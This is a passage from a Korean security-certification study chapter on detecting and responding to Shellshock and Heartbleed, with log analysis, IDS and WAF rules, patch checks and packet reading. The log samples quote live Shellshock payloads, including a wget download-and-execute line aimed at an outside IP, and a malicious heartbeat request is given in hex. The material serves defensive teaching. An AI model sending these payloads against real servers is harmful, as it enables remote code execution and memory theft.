+<figcaption><b>그림 K19-5</b> CGI 경로. CGI 규약은 요청 헤더를 <code>HTTP_헤더이름</code> 환경 변수로 넘긴다. 공격자는 어느 헤더에든 문자열을 넣을 수 있으므로 User-Agent만의 문제가 아니다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>경로</th><th>공격자가 값을 넣는 곳</th><th>환경 변수</th><th>성립 조건</th></tr></thead>
+<tbody>
+<tr><td>웹 CGI</td><td>HTTP(HyperText Transfer Protocol) 요청 헤더(User-Agent, Referer, Cookie, 임의 헤더)</td><td><code>HTTP_USER_AGENT</code> 등</td><td>CGI가 bash 스크립트이거나 내부에서 bash를 실행. 인증 불필요</td></tr>
+<tr><td>DHCP 클라이언트</td><td>악성 DHCP 서버가 보내는 옵션 값</td><td>dhclient가 스크립트에 넘기는 옵션 변수</td><td>클라이언트가 bash 스크립트(dhclient-script)로 옵션을 처리. 같은 네트워크의 가짜 DHCP 서버(Rogue DHCP Server)가 필요</td></tr>
+<tr><td>OpenSSH 강제 명령</td><td>접속 시 요청한 명령 문자열</td><td><code>SSH_ORIGINAL_COMMAND</code></td><td>정해진 명령만 허용하려고 ForceCommand를 쓴 계정. 인증된 사용자가 제한을 벗어나는 권한 상승(Privilege Escalation)</td></tr>
+</tbody>
+</table>
+</div>
+
+<h3>접근 로그에서 찾기</h3>
+
+<p>Apache(Apache HTTP Server)의 combined 형식 접근 로그는 Referer와 User-Agent를 남긴다. 다음은 하루치 로그에서 추린 줄이다.</p>
+
+<pre><code>203.0.113.66 - - [25/Sep/2014:03:12:44 +0900] "GET /cgi-bin/status.cgi HTTP/1.1" 500 612 "-" "() { :;}; /usr/bin/id"
+203.0.113.66 - - [25/Sep/2014:03:13:02 +0900] "GET /cgi-bin/status.cgi HTTP/1.1" 200 48 "-" "() { :;}; echo; /usr/bin/id; exit"
+198.51.100.23 - - [25/Sep/2014:05:40:19 +0900] "GET /cgi-bin/test.sh HTTP/1.0" 404 210 "() { :;}; /bin/bash -c \"wget -q -O /tmp/.x http://198.51.100.23/x …(이하 생략)\"" "-"
+192.0.2.77 - - [25/Sep/2014:06:01:55 +0900] "GET / HTTP/1.1" 200 4410 "-" "() { :; }; echo; echo; /bin/bash -c 'echo SCAN-OK'"</code></pre>
+<ul>
+<li>1행: User-Agent 자리가 <code>() { :;};</code>로 시작한다. Shellshock 시도다. 응답 <strong>500</strong>은 CGI가 실행되었지만 출력 첫 줄이 HTTP 헤더 꼴이 아니었다는 뜻이다. 주입한 <code>id</code>의 출력이 헤더 자리에 먼저 찍혔을 가능성이 높다. 같은 시각 error_log를 함께 본다.</li>
+<li>2행: <code>echo;</code>로 빈 줄을 먼저 찍어 헤더를 끝낸 뒤 명령 결과가 본문으로 나가게 한 형태다. 끝의 <code>exit</code>는 bash를 그 자리에서 끝내 원래 CGI 스크립트가 실행되지 않게 한다(<code>exit</code>가 없으면 주입한 명령 뒤에 스크립트가 평소대로 돌아, 그 출력까지 본문에 붙는다). 응답 <strong>200</strong>, 크기 48바이트는 <code>id</code> 한 줄 출력(<code>uid=48(apache) gid=48(apache) groups=48(apache)</code>와 줄바꿈)과 맞는 크기다. <strong>명령이 실행되어 결과가 공격자에게 나갔다</strong>고 보고 침해 조사로 넘어간다.</li>
+<li>3행: 문자열이 Referer 자리에 있다. 다운로드 명령으로 2차 악성코드(Malware)를 받으려 했다. 응답 <strong>404</strong>는 그 CGI 경로가 없다는 뜻이므로 이 요청 자체는 실패다. 그러나 출발지가 다른 경로를 더 두드렸는지 같은 IP로 다시 검색한다.</li>
+<li>4행: CGI가 아닌 <code>/</code>에 보낸 대량 스캔이다. 정적 페이지는 bash를 실행하지 않으므로 응답 200이어도 성공이 아니다. 응답 크기 4410이 평소 첫 페이지 크기와 같은지로 확인한다.</li>
+</ul>
+
+<pre><code>[Thu Sep 25 03:12:44.218811 2014] [cgi:error] [pid 2211] [client 203.0.113.66:51234] malformed header from script 'status.cgi': Bad header: uid=48(apache) gid=48(apache)</code></pre>
+<ul>
+<li>1행 요청과 같은 시각의 error_log다(Apache 2.4 형식. 2.2는 날짜 뒤에 <code>[error]</code>만 붙는 등 꼴이 조금 다르지만 <code>malformed header from script</code>라는 핵심 문구는 같다). <code>malformed header from script</code>는 CGI 출력의 첫 줄이 헤더 형식이 아니었다는 메시지이고, 그 첫 줄이 <code>uid=48(apache) …</code>, 곧 <code>id</code> 명령의 결과다. 응답은 500이었지만 <strong>명령은 실행되었다</strong>. 응답 코드만 보고 "실패"로 판정하면 안 되는 이유다.</li>
+<li><code>uid=48(apache)</code>: 명령이 웹 서버 계정 권한으로 실행되었다. 이어지는 권한 상승 시도와 이 계정 소유의 새 파일을 찾는다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 250" role="img" aria-labelledby="k19f6t" xmlns="http://www.w3.org/2000/svg"><title id="k19f6t">Shellshock 로그의 응답 코드 해석</title>
+<rect x="20" y="20" width="160" height="40" rx="6" class="bx-note"/><text x="100" y="45" class="t-c t-b">응답 코드</text>
+<rect x="190" y="20" width="250" height="40" rx="6" class="bx-note"/><text x="315" y="45" class="t-c t-b">뜻</text>
+<rect x="450" y="20" width="250" height="40" rx="6" class="bx-note"/><text x="575" y="45" class="t-c t-b">판정</text>
+<rect x="20" y="70" width="160" height="40" rx="6" class="bx-cipher"/><text x="100" y="95" class="t-c">200 + 작은 크기</text>
+<rect x="190" y="70" width="250" height="40" rx="6" class="bx"/><text x="315" y="95" class="t-c t-sk">CGI 실행, 결과가 본문으로 나감</text>
+<rect x="450" y="70" width="250" height="40" rx="6" class="bx-cipher"/><text x="575" y="95" class="t-c t-b">실행됨 → 침해 조사</text>
+<rect x="20" y="120" width="160" height="40" rx="6" class="bx-cipher"/><text x="100" y="145" class="t-c">500</text>
+<rect x="190" y="120" width="250" height="40" rx="6" class="bx"/><text x="315" y="145" class="t-c t-sk">CGI 실행, 출력이 헤더 형식 아님</text>
+<rect x="450" y="120" width="250" height="40" rx="6" class="bx-cipher"/><text x="575" y="145" class="t-c t-b">실행됐을 수 있음 → error_log</text>
+<rect x="20" y="170" width="160" height="40" rx="6" class="bx-plain"/><text x="100" y="195" class="t-c">404 · 403</text>
+<rect x="190" y="170" width="250" height="40" rx="6" class="bx"/><text x="315" y="195" class="t-c t-sk">대상 CGI 없음·접근 거부</text>
+<rect x="450" y="170" width="250" height="40" rx="6" class="bx-proc"/><text x="575" y="195" class="t-c">이 요청은 실패(시도 기록)</text>
+<text x="360" y="236" class="t-c t-s">정적 파일 경로에 대한 200은 bash가 돌지 않았으므로 실패다. 경로가 CGI인지 먼저 본다</text>
+</svg>
+<figcaption><b>그림 K19-6</b> 응답 코드로 성공 여부를 가늠하는 법(단순화). 응답 코드는 CGI 실행 결과일 뿐이고, 명령이 백그라운드로 돌았다면 어느 코드든 실행되었을 수 있다. 확정은 서버의 프로세스·파일·연결 흔적으로 한다.</figcaption>
+</figure>
+
+<pre><code># grep -E '\(\) ?\{' /var/log/httpd/access_log | awk '{print $1}' | sort | uniq -c | sort -rn | head
+    212 192.0.2.77
+     14 198.51.100.23
+      2 203.0.113.66
+# grep -E '\(\) ?\{' /var/log/httpd/access_log | awk '$9 == 200 || $9 == 500' | grep cgi-bin
+(1행·2행이 나온다)</code></pre>
+<ul>
+<li>첫 명령: <code>() {</code> 또는 <code>(){</code> 꼴이 있는 줄을 골라 출발지 IP별로 센다. 212건의 192.0.2.77은 대량 스캐너, 2건의 203.0.113.66은 표적 시도로 보인다. 건수가 적은 쪽이 오히려 더 위험할 수 있다.</li>
+<li>둘째 명령: 아홉째 필드(응답 코드)가 200 또는 500이고 CGI 경로인 줄만 남긴다. 실제로 bash가 돌았을 후보다.</li>
+</ul>
+
+<h3>IDS 규칙으로 잡기</h3>
+
+<pre><code>alert tcp $EXTERNAL_NET any -> $HTTP_SERVERS $HTTP_PORTS (msg:"WEB Shellshock attempt - function definition in HTTP header"; flow:to_server,established; content:"() {"; http_header; classtype:attempted-admin; sid:1001901; rev:1;)</code></pre>
+<ul>
+<li><code>flow:to_server,established</code>: 연결이 성립한 뒤 서버로 가는 방향만 본다.</li>
+<li><code>content:"() {"; http_header;</code>: HTTP 헤더 영역에 <code>() {</code>가 있는지 본다. 정상 헤더 값에는 거의 나오지 않는 문자열이라 오탐이 적다.</li>
+<li>한계: 응답이 아니라 시도를 잡는다. 성공 여부는 위의 로그 판정으로 따로 본다. URI나 본문에 넣은 경우(CGI는 질의 문자열도 환경 변수 <code>QUERY_STRING</code>으로 넘긴다)까지 잡으려면 규칙을 추가한다. 규칙 문법은 <a href="k16-security-devices.html">CHAPTER 16</a>.</li>
+</ul>
+
+<div class="tip"><strong>답안 쓰는 법 — Shellshock 로그 문제</strong>
+<ul>
+<li>공격명: "Shellshock(Bash 환경 변수 함수 정의 처리 취약점, CVE-2014-6271)".</li>
+<li>근거: "User-Agent 헤더 값이 <code>() { :;};</code>로 시작하고 그 뒤에 명령(<code>/usr/bin/id</code>)이 붙어 있다. 대상이 <code>/cgi-bin/</code> 경로다." 응답 코드와 크기를 함께 인용해 성공 가능성을 판정한다.</li>
+<li>대응: 즉시(IPS·WAF 차단 규칙, 불필요한 CGI 비활성화), 근본(bash 업데이트), 사후(웹 계정 프로세스·/tmp 파일·외부 연결 점검).</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>combined 형식 로그에는 Cookie나 임의 헤더가 남지 않는다. 접근 로그에 흔적이 없다고 "공격 없음"이라 결론 내리지 않는다. IDS 경보, WAF 감사 로그(Audit Log), 패킷 캡처를 함께 본다.</li>
+<li>응답 500을 "실패"로 판정하는 것이 가장 흔한 오답이다. 500은 CGI가 실행되었다는 뜻이고, 주입한 명령이 헤더를 망가뜨린 결과일 수 있다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 4 -->
+<h2 id="s4">4. Shellshock 점검과 대응</h2>
+
+<p><strong>정의.</strong> Shellshock 점검은 ① 설치된 bash가 수정판인지, ② 원격 입력이 bash에 닿는 경로(CGI 등)가 있는지, ③ 이미 침해되었는지를 차례로 확인하는 일이다. 대응은 그 역순으로 고리를 끊는다.</p>
+
+<pre><code># bash --version | head -1
+GNU bash, version 4.2.45(1)-release (x86_64-redhat-linux-gnu)
+# rpm -q bash
+bash-4.2.45-5.el7.x86_64
+# rpm -q --changelog bash | grep -E 'CVE-2014-(6271|7169)'
+(출력 없음)</code></pre>
+<ul>
+<li><code>bash --version</code>: 상류 버전(4.2.45)만 보인다. 배포판은 버전 번호를 그대로 두고 보안 수정을 덧붙이는(백포트[Backport]) 일이 많아서, <strong>버전 번호만으로는 판정할 수 없다</strong>.</li>
+<li><code>rpm -q --changelog bash | grep CVE-…</code>: 패키지 변경 기록에 해당 CVE 수정이 있는지 본다. 출력이 없으면 수정이 들어 있지 않은 패키지다(취약). 2절의 시험 명령과 함께 판정한다.</li>
+</ul>
+
+<pre><code># ls -l /bin/sh
+lrwxrwxrwx. 1 root root 4 Mar  3  2014 /bin/sh -> bash
+# grep -rlE '^#! ?/bin/(ba)?sh' /var/www/cgi-bin/
+/var/www/cgi-bin/status.cgi
+/var/www/cgi-bin/backup.sh
+# grep -nE 'ScriptAlias|ExecCGI' /etc/httpd/conf/httpd.conf
+244:ScriptAlias /cgi-bin/ "/var/www/cgi-bin/"</code></pre>
+<ul>
+<li><code>/bin/sh -> bash</code>: 이 시스템에서는 <code>/bin/sh</code>로 쓴 스크립트와 <code>system()</code> 호출도 bash로 돈다. 공격 경로가 넓다.</li>
+<li><code>grep -rlE '^#! ?/bin/(ba)?sh'</code>: 셸 스크립트로 된 CGI를 찾는다. 이것들이 원격 입력이 bash에 닿는 직접 경로다.</li>
+<li><code>ScriptAlias /cgi-bin/</code>: CGI가 켜져 있다. 쓰지 않는다면 이 줄을 주석 처리하고 mod_cgi를 내린다.</li>
+</ul>
+
+<pre><code># yum update bash                       (레드햇 계열)
+# apt-get install --only-upgrade bash   (데비안 계열)
+# env x='() { :;}; echo vulnerable' bash -c "echo this is a test"
+this is a test</code></pre>
+<ul>
+<li>bash는 실행될 때마다 디스크의 실행 파일을 새로 읽으므로, 업데이트 직후 새로 뜨는 bash부터 수정판이 된다. 그러나 이미 공격으로 떠 있는 프로세스(백도어[Backdoor], 리버스 셸[Reverse Shell])는 그대로 남는다. 업데이트가 침해 조사를 대신하지 않는다.</li>
+</ul>
+
+<h3>즉시 차단: WAF 규칙</h3>
+
+<pre><code>SecRule REQUEST_HEADERS|ARGS "@contains () {" \
+    "id:1019001,phase:2,deny,status:403,log,msg:'Shellshock attempt'"</code></pre>
+<ul>
+<li>ModSecurity 형식의 웹 방화벽(WAF, Web Application Firewall) 규칙이다. <code>REQUEST_HEADERS|ARGS</code>: 모든 요청 헤더 값과 모든 매개변수 값을 검사 대상으로 한다.</li>
+<li><code>@contains () {</code>: 값에 이 문자열이 들어 있으면 일치한다.</li>
+<li>검사 대상은 좁힐 수도 있다. <code>REQUEST_HEADERS:User-Agent</code>처럼 콜론 뒤에 이름을 쓰면 그 헤더 하나만 본다. Shellshock 문자열은 어느 헤더에든 들어갈 수 있으므로(3절), User-Agent만 보는 규칙은 Referer·Cookie·임의 헤더에 넣은 시도를 놓친다.</li>
+<li><code>phase:2</code>: 요청 본문까지 읽은 뒤 검사한다(POST 매개변수 포함). <code>deny,status:403</code>: 403으로 거부한다. <code>log</code>: 감사 로그에 남긴다.</li>
+<li>WAF 규칙은 패치까지의 시간을 버는 <strong>임시 조치</strong>다. 문자열 변형이나 HTTP 외 경로(DHCP 등)는 막지 못한다.</li>
+</ul>
+
+<h3>침해 여부 확인</h3>
+
+<pre><code># ps -u apache -o pid,ppid,etime,cmd
+  PID  PPID     ELAPSED CMD
+ 2211  2188  2-03:11:18 /usr/sbin/httpd
+ 2212  2188  2-03:11:18 /usr/sbin/httpd
+ 6630     1    08:02:41 /tmp/.x -c 198.51.100.23
+# netstat -tnp | grep 6630
+tcp        0      0 192.0.2.10:44718        198.51.100.23:8080      ESTABLISHED 6630/.x
+# ls -la /tmp | grep -E ' \.'
+-rwxr-xr-x.  1 apache apache 61440 Sep 25 05:41 .x</code></pre>
+<ul>
+<li><code>ps -u apache</code>: 웹 서버 계정으로 도는 프로세스 가운데 httpd 자식(부모 2188은 root로 도는 httpd 주 프로세스)이 아닌 <code>/tmp/.x</code>가 있다. 부모(PPID)가 1인 것은 원래 부모(CGI를 실행한 셸)가 끝나 고아가 되었다는 뜻이다. 공격으로 뜬 프로세스의 전형적인 모습이다.</li>
+<li><code>netstat -tnp</code>(<code>ss -tnp</code>도 같은 정보를 준다): 그 프로세스가 외부 198.51.100.23:8080에 연결을 맺고 있다. 3행 로그의 다운로드 주소와 같은 IP다.</li>
+<li><code>/tmp/.x</code>: 점으로 시작해 <code>ls</code> 기본 출력에서 숨는 실행 파일, 소유자 apache, 생성 시각 05:41은 3행 로그(05:40:19) 직후다. 3행은 404였으므로, 같은 출발지가 다른 경로로 성공한 요청이 있는지 다시 찾아야 한다.</li>
+<li>조치: 네트워크 격리 → 증거 보존(메모리·디스크) → 프로세스 종료·파일 제거 → 웹 계정의 crontab·시작 스크립트 점검. 침해 대응 절차는 <a href="k18-incident-scenarios.html">CHAPTER 18</a>을 본다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 230" role="img" aria-labelledby="k19f7t" xmlns="http://www.w3.org/2000/svg"><title id="k19f7t">Shellshock 대응의 세 층</title><defs><marker id="k19f7a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="30" width="210" height="150" rx="6" class="bx-key"/>
+<text x="125" y="56" class="t-c t-b">즉시(시간 벌기)</text>
+<text x="125" y="86" class="t-c t-sk">IPS 시그니처 "() {"</text>
+<text x="125" y="110" class="t-c t-sk">WAF 차단 규칙</text>
+<text x="125" y="134" class="t-c t-sk">쓰지 않는 CGI 끄기</text>
+<text x="125" y="160" class="t-c t-s">변형·HTTP 외 경로는 못 막음</text>
+<rect x="255" y="30" width="210" height="150" rx="6" class="bx-proc"/>
+<text x="360" y="56" class="t-c t-b">근본(고리 제거)</text>
+<text x="360" y="86" class="t-c t-sk">bash 패키지 업데이트</text>
+<text x="360" y="110" class="t-c t-sk">시험 명령·changelog 확인</text>
+<text x="360" y="134" class="t-c t-sk">CGI를 bash 밖으로 재작성</text>
+<text x="360" y="160" class="t-c t-s">후속 CVE까지 수정판인지</text>
+<rect x="490" y="30" width="210" height="150" rx="6" class="bx-cipher"/>
+<text x="595" y="56" class="t-c t-b">사후(이미 뚫렸나)</text>
+<text x="595" y="86" class="t-c t-sk">웹 계정 프로세스·연결</text>
+<text x="595" y="110" class="t-c t-sk">/tmp·숨김 파일·crontab</text>
+<text x="595" y="134" class="t-c t-sk">로그의 200·500 요청 추적</text>
+<text x="595" y="160" class="t-c t-s">발견 시 침해 대응 절차로</text>
+<path d="M230 105 L253 105" class="ln" marker-end="url(#k19f7a)"/>
+<path d="M465 105 L488 105" class="ln" marker-end="url(#k19f7a)"/>
+<text x="360" y="212" class="t-c t-s">세 층을 모두 써야 만점이다. "패치"만 쓰면 사후 조치가 빠진다</text>
+</svg>
+<figcaption><b>그림 K19-7</b> Shellshock 대응의 세 층. 업데이트는 앞으로의 공격을 막을 뿐, 이미 뜬 프로세스나 심어진 파일은 지우지 않는다.</figcaption>
+</figure>
+
+<div class="tip"><strong>답안 쓰는 법 — 점검 결과 판정</strong>
+<ul>
+<li>"시험 명령 출력에 <code>vulnerable</code>이 찍히므로 취약. bash를 배포판 보안 업데이트로 갱신하고, 같은 명령으로 <code>vulnerable</code>이 나오지 않는지 다시 확인한다."</li>
+<li>버전 문자열만 주어진 문제는 "버전 번호만으로는 판정 불가, 패키지 변경 기록에서 CVE 수정 여부를 확인"이 모범답안이다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>대응으로 "bash를 삭제한다"는 답은 감점이다. 시스템 스크립트 다수가 bash에 의존한다. 업데이트가 답이다.</li>
+<li>WAF·IPS 차단만 쓰고 끝내지 않는다. DHCP 클라이언트나 SSH 강제 명령 경로는 웹 장비를 지나지 않는다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 5 -->
+<h2 id="s5">5. Heartbleed의 원리: 길이를 믿은 복사</h2>
+
+<p><strong>정의.</strong> Heartbleed(CVE-2014-0160)는 OpenSSL 1.0.1~1.0.1f의 TLS 하트비트 확장(Heartbeat Extension) 구현이, 하트비트 요청에 적힌 페이로드 길이(payload_length)를 실제로 받은 레코드 길이와 비교하지 않고 그 길이만큼 메모리를 복사해 돌려주던 버퍼 과다 읽기(Buffer Over-read) 결함이다. 한 번의 요청으로 최대 64KB(2¹⁶−1바이트)의 프로세스 메모리가 상대에게 넘어갔고, 요청을 반복하면 다른 영역을 계속 읽을 수 있었다. 1.0.1g에서 고쳐졌으며, 하트비트 기능이 없는 1.0.0·0.9.8 계열은 해당되지 않는다. TLS 레코드 구조는 <a href="../../pilgi/vol2-concepts/s21-vpn-wireless-concept.html#s6">필기 SECTION 21의 6절</a>을 본다.</p>
+
+<div class="motive"><strong>하트비트는 왜 있었나 — 그리고 무엇을 놓쳤나</strong>
+연결을 유지하는 중에 상대가 살아 있는지 확인하려면 데이터를 보내 봐야 한다. 특히 UDP 위의 DTLS(Datagram Transport Layer Security)에서는 연결 상태가 없어, 재협상 같은 무거운 절차 없이 "살아 있니?"를 물을 가벼운 메시지가 필요했다. 하트비트 확장은 요청자가 임의의 페이로드를 보내면 응답자가 그 페이로드를 그대로 돌려주는 단순한 메아리다. 규격은 "페이로드 길이가 너무 크면 메시지를 조용히 버린다"고 정했지만, OpenSSL 구현은 이 검사를 빠뜨렸다. 요청자가 "64KB 보냈다"고 적고 실제로는 1바이트도 안 보내면, 서버는 받은 버퍼 뒤에 이어진 메모리를 64KB만큼 메아리로 돌려줬다. 검증되지 않은 길이 필드를 믿는 것은 버퍼 오버플로와 같은 뿌리의 실수다. 차이는 쓰기가 아니라 <strong>읽기</strong>를 넘쳤다는 것, 그래서 서버가 죽지도 않고 로그도 남기지 않았다는 것이다.
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 250" role="img" aria-labelledby="k19f8t" xmlns="http://www.w3.org/2000/svg"><title id="k19f8t">하트비트 레코드의 필드 배치</title>
+<text x="20" y="24" class="t-b">TLS 레코드 헤더(평문으로 보인다)</text>
+<rect x="20" y="36" width="110" height="44" rx="4" class="bx-note"/><text x="75" y="56" class="t-c t-sk">Content Type</text><text x="75" y="73" class="t-c t-s">1B · 24 = 0x18</text>
+<rect x="130" y="36" width="120" height="44" rx="4" class="bx-note"/><text x="190" y="56" class="t-c t-sk">Version</text><text x="190" y="73" class="t-c t-s">2B · 03 01~03 03</text>
+<rect x="250" y="36" width="120" height="44" rx="4" class="bx-key"/><text x="310" y="56" class="t-c t-sk">Length</text><text x="310" y="73" class="t-c t-s">2B · 실제 길이</text>
+<text x="20" y="112" class="t-b">HeartbeatMessage(레코드 본문)</text>
+<rect x="20" y="124" width="110" height="44" rx="4" class="bx-plain"/><text x="75" y="144" class="t-c t-sk">Type</text><text x="75" y="161" class="t-c t-s">1B · 1 요청, 2 응답</text>
+<rect x="130" y="124" width="140" height="44" rx="4" class="bx-key"/><text x="200" y="144" class="t-c t-sk">payload_length</text><text x="200" y="161" class="t-c t-s">2B · 주장한 길이</text>
+<rect x="270" y="124" width="250" height="44" rx="4" class="bx-plain"/><text x="395" y="144" class="t-c t-sk">payload</text><text x="395" y="161" class="t-c t-s">payload_length 바이트(이어야 함)</text>
+<rect x="520" y="124" width="180" height="44" rx="4" class="bx"/><text x="610" y="144" class="t-c t-sk">padding</text><text x="610" y="161" class="t-c t-s">16바이트 이상</text>
+<rect x="20" y="192" width="680" height="44" rx="6" class="bx-proc"/>
+<text x="360" y="212" class="t-c t-sk">올바른 구현의 검사: 1 + 2 + payload_length + 16 ≤ Length 가 아니면 조용히 버린다</text>
+<text x="360" y="229" class="t-c t-s">취약 구현은 이 비교 없이 payload_length만큼 복사했다</text>
+</svg>
+<figcaption><b>그림 K19-8</b> 하트비트 레코드의 필드 배치. 노란 칸 두 개(레코드의 실제 길이와 메시지가 주장한 길이)를 비교하지 않은 것이 결함의 전부다.</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 330" role="img" aria-labelledby="k19f9t" xmlns="http://www.w3.org/2000/svg"><title id="k19f9t">정상 요청과 악성 요청의 메모리 복사</title><defs><marker id="k19f9a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f9b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="20" y="22" class="t-b">정상: payload_length = 4, payload = "bird"</text>
+<rect x="20" y="34" width="60" height="34" rx="3" class="bx-plain"/><text x="50" y="56" class="t-c t-m t-sk">01</text>
+<rect x="80" y="34" width="70" height="34" rx="3" class="bx-key"/><text x="115" y="56" class="t-c t-m t-sk">00 04</text>
+<rect x="150" y="34" width="90" height="34" rx="3" class="bx-plain"/><text x="195" y="56" class="t-c t-m t-sk">bird</text>
+<rect x="240" y="34" width="110" height="34" rx="3" class="bx"/><text x="295" y="56" class="t-c t-s">padding 16B</text>
+<path d="M360 51 L408 51" class="ln" marker-end="url(#k19f9a)"/>
+<rect x="410" y="34" width="60" height="34" rx="3" class="bx-plain"/><text x="440" y="56" class="t-c t-m t-sk">02</text>
+<rect x="470" y="34" width="70" height="34" rx="3" class="bx-key"/><text x="505" y="56" class="t-c t-m t-sk">00 04</text>
+<rect x="540" y="34" width="90" height="34" rx="3" class="bx-plain"/><text x="585" y="56" class="t-c t-m t-sk">bird</text>
+<text x="640" y="56" class="t-s">+ padding</text>
+<text x="20" y="108" class="t-b">악성: Length = 3, payload_length = 0x4000(16,384), payload 없음</text>
+<rect x="20" y="120" width="60" height="34" rx="3" class="bx-plain"/><text x="50" y="142" class="t-c t-m t-sk">01</text>
+<rect x="80" y="120" width="70" height="34" rx="3" class="bx-cipher"/><text x="115" y="142" class="t-c t-m t-sk">40 00</text>
+<text x="160" y="142" class="t-s">← 레코드는 여기서 끝(3바이트)</text>
+<text x="20" y="190" class="t-b">서버 메모리(수신 버퍼와 그 뒤, 내용은 예시)</text>
+<rect x="20" y="202" width="90" height="40" rx="3" class="bx-plain"/><text x="65" y="227" class="t-c t-m t-sk">01 40 00</text>
+<rect x="110" y="202" width="170" height="40" rx="3" class="bx-cipher"/><text x="195" y="227" class="t-c t-s">이전 요청: Cookie: sid=…</text>
+<rect x="280" y="202" width="180" height="40" rx="3" class="bx-cipher"/><text x="370" y="227" class="t-c t-s">POST 본문: pw=…</text>
+<rect x="460" y="202" width="240" height="40" rx="3" class="bx-key"/><text x="580" y="227" class="t-c t-s">개인키 조각이 있을 수도</text>
+<path d="M110 256 L700 256" class="ln-bad" marker-end="url(#k19f9b)"/>
+<text x="405" y="276" class="t-c t-sb">payload 자리부터 16,384바이트를 그대로 복사해 응답에 실음</text>
+<text x="360" y="312" class="t-c t-s">응답 = 1 + 2 + 16,384 + 16 = 16,403바이트 → 레코드 최대 크기(16,384)를 넘어 두 레코드로 나뉘어 나간다</text>
+</svg>
+<figcaption><b>그림 K19-9</b> 정상 요청과 악성 요청(값은 계산용 예시, 메모리 배치는 단순화). 무엇이 새는지는 그 순간 버퍼 주변에 무엇이 있었는지에 달렸다. 그래서 공격자는 요청을 수없이 반복한다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>새어 나갈 수 있던 것</th><th>왜 위험한가</th><th>대응</th></tr></thead>
+<tbody>
+<tr><td>세션 쿠키(Session Cookie)·인증 토큰</td><td>로그인 없이 사용자 세션 탈취</td><td>모든 세션 무효화</td></tr>
+<tr><td>요청 본문의 ID·비밀번호</td><td>계정 탈취</td><td>비밀번호 변경 안내</td></tr>
+<tr><td>서버 개인키(Private Key) 또는 그 소인수 조각</td><td>서버 위장, 과거 RSA 키 전송 세션 해독</td><td>새 키 생성, 인증서 재발급, 옛 인증서 폐기</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="deep"><strong>심화 — 왜 "로그에 흔적이 없다"고 하나, 그리고 왜 64KB인가</strong>
+<p>하트비트는 TLS 계층의 제어 메시지라 웹 서버의 접근 로그(HTTP 요청 단위)에 기록되지 않는다. OpenSSL도 하트비트를 기록하지 않았다. 서버는 정상 동작처럼 메아리를 돌려줬을 뿐 오류도 내지 않았다. 따라서 공개 전에 일어난 악용 여부는 서버 로그로는 판단할 수 없고, 당시의 패킷 캡처나 IDS 기록이 있을 때만 확인할 수 있다. 이것이 "악용 흔적이 없어도 키를 교체하라"는 권고의 근거다.</p>
+<p>payload_length 필드가 16비트이므로 주장할 수 있는 최대값이 65,535이다. 그래서 요청 한 번에 최대 약 64KB다. 하트비트는 핸드셰이크가 끝나기 전에도 보낼 수 있었고, 그때는 암호화(Encryption)되지 않은 채 오가므로 IDS가 내용까지 볼 수 있었다. 핸드셰이크 뒤에 암호화해 보내도 레코드 헤더(타입 24, 길이)는 평문이므로 "작은 요청, 큰 응답"이라는 모양은 여전히 보인다.</p>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>Heartbleed는 서버만의 문제가 아니다. 취약한 OpenSSL을 쓰는 <strong>클라이언트</strong>도 악성 서버에 접속하면 같은 방식으로 메모리가 샌다.</li>
+<li>TLS 버전과 무관하다. TLS 1.2로만 설정해도 취약한 OpenSSL이면 해당된다. 대응은 버전 설정이 아니라 라이브러리 패치다.</li>
+<li>버퍼 오버플로(쓰기)가 아니라 과다 읽기다. 서버가 죽거나 코드가 실행되는 것이 아니라 정보가 새는 기밀성(Confidentiality) 침해.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 6 -->
+<h2 id="s6">6. Heartbleed 탐지와 대응</h2>
+
+<p><strong>정의.</strong> Heartbleed 탐지는 네트워크에서 "타입 24(하트비트) 레코드의 작은 요청에 큰 응답"을 찾는 일이고, 점검은 서버가 쓰는 OpenSSL이 수정판인지 확인하는 일이다. 대응은 <strong>패치 → 재시작 → 키 교체 → 인증서 폐기 → 세션·비밀번호 정리</strong>의 순서가 핵심이다.</p>
+
+<h3>패킷에서 읽기</h3>
+
+<pre><code>[요청] 203.0.113.9:53412 → 192.0.2.10:443   TCP 페이로드 8바이트
+18 03 02 00 03 01 40 00
+
+[응답] 192.0.2.10:443 → 203.0.113.9:53412   TCP 세그먼트 여러 개, 합계 16,413바이트
+18 03 02 40 00 02 40 00 7a 1c 03 9e 47 45 54 20 2f 6d 79 70 61 67 65 …
+…(중략)…
+18 03 02 00 13 …</code></pre>
+<ul>
+<li><code>18</code>: 레코드 타입 24, 하트비트. 평소 통신(타입 23 응용 데이터, 0x17)에서는 보기 드문 값이다.</li>
+<li><code>03 02</code>: TLS 1.1. <code>00 03</code>: 레코드 본문이 <strong>3바이트</strong>뿐이다.</li>
+<li><code>01</code>: 하트비트 요청. <code>40 00</code>: payload_length = 16,384. 3바이트짜리 레코드에 16,384바이트 페이로드가 있다고 주장한다. <strong>이 불일치가 결정적 근거</strong>다.</li>
